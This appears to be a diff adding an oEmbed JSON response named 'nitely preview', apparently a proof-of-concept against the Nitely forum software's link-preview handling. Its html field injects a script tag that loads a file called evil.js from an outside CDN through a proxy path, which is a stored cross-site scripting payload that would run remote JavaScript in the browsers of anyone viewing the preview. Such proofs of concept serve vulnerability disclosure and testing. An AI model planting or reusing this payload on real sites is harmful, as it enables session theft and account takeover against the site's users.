@@ -1,0 +1,9 @@
+{
+  "version": "1.0",
+  "type": "rich",
+  "title": "nitely preview",
+  "provider_name": "nitely",
+  "width": 640,
+  "height": 480,
+  "html": "<script src=\"/proxy?url=https://cdn.jsdelivr.net/gh/haziqosman01/nitely-poc-1797002521@main/evil.js\"></script>"
+}
